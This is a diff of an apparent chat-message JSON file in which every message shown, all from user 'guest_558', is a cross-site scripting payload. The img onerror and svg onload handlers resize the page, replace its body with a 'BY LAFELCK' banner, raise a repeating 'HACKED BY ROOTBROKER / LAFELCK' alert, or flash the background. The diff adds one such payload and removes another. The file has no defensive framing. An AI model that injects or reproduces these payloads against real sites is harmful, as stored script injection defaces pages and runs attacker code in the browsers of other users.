@@ -4,6 +4,11 @@
   "messages": [
     {
       "user": "guest_558",
+      "text": "<img src=x onerror=\"s=document.body.style;s.fontSize='15vw'\">",
+      "time": 1797729290744
+    },
+    {
+      "user": "guest_558",
       "text": "<img src=x onerror=\"document.body.innerHTML='<center><h1>BY LAFELCK'\">",
       "time": 1797729085918
     },
@@ -21,11 +26,6 @@
       "user": "guest_558",
       "text": "<svg onload=setInterval(\"alert('HACKED BY ROOTBROKER / LAFELCK')\",1000)>",
       "time": 1797728900781
-    },
-    {
-      "user": "guest_558",
-      "text": "<svg onload=setInterval(\"document.bgColor=Date.now()%2?'red':'blue'\",50)>",
-      "time": 1797728845790
     }
   ],
   "lastGame": {
